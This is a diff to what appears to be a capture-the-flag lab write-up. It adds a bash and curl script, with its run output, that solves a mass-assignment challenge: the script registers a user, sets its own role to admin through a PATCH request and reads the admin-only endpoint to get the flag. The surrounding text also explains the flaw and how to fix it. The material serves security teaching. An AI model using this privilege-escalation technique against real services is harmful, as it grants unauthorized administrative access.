@@ -112,6 +112,44 @@ $ python3 solves/s38_massassign.py
 
 **Why it works:** `u.update(request.json)` trusts the client to send only allowed keys. Fix: copy only an allowlist (`for k in ("email",): …`), or use DTO/serializer classes with explicit writable fields.
 
+### Kali terminal solution
+
+The same lab challenge solved from a Kali Linux terminal with standard tools (verified: the script below is run by `run_all.py` and must print the flag, see `RESULTS.md`).
+
+<!-- BEGIN demo-kali s38 -->
+_File: `challenges/web/scripts/lab/solves/s38_massassign.sh` (run from `solves/`)_
+
+```bash
+#!/usr/bin/env bash
+# 38 Mass assignment from a Kali terminal: the PATCH response echoes `role`; send it yourself.
+set -eu            # (no pipefail: `cmd | head` would abort on SIGPIPE)
+T=http://localhost:5000
+tok=$(curl -s -H 'Content-Type: application/json' -d '{"username":"player"}' $T/api/v1/register | jq -r .token)
+H="Authorization: Bearer $tok"
+echo "[*] stats as user: $(curl -s -H "$H" $T/api/v1/admin/stats)"
+curl -s -X PATCH -H "$H" -H 'Content-Type: application/json' -d '{"email":"p@x"}' $T/api/v1/users/me; echo
+curl -s -X PATCH -H "$H" -H 'Content-Type: application/json' -d '{"role":"admin"}' $T/api/v1/users/me; echo
+curl -s -H "$H" $T/api/v1/admin/stats | tee /tmp/wk/w38; echo
+echo "[+] FLAG: $(grep -ao 'FLAG{[^}]*}' /tmp/wk/w38 | head -1)"
+```
+<!-- END demo-kali s38 -->
+
+Output of the verified run:
+
+<!-- BEGIN demo-kali-output s38 -->
+```text
+$ bash solves/s38_massassign.sh
+[*] stats as user: {"error":"admin only"}
+{"email":"p@x","role":"user","username":"player"}
+
+{"email":"p@x","role":"admin","username":"player"}
+
+{"flag":"FLAG{mass_assignment_promoted_me}"}
+
+[+] FLAG: FLAG{mass_assignment_promoted_me}
+```
+<!-- END demo-kali-output s38 -->
+
 ## Troubleshooting and advanced approaches
 
 ### Common mistakes and dead ends
